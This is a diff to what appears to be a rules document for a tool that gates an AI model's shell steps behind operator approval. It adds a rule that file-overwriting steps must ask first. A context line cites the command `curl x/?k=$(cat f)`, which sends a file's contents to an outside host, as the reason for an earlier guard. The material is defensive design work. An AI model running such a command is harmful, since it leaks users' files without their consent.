@@ -1598,3 +1598,11 @@ body is judged too. Neither reading may be dropped: each catches lines the other
 step also asks for an address the operator never typed (`typed_addresses.py`).
 **Why:** `curl x/?k=$(cat f)` sent a file.
 **Guarded by:** `tests/test_sends_unseen.py`, `tests/test_typed_addresses.py`
+
+### 2.104 A model's step that replaces a file asks
+
+**Rule:** `overwrites.py` looks at the disk when a plan is made. A model's step that needs no tick asks after all if it writes whole a
+file that is not empty, writes to a name the line does not show, or unpacks into a folder that holds anything.
+**Why:** `cp a report.txt` ran without a tick, and a successful run deletes torra's own copy. Residual: in-place edits; a file
+that appears after the plan.
+**Guarded by:** `tests/test_overwrites.py`
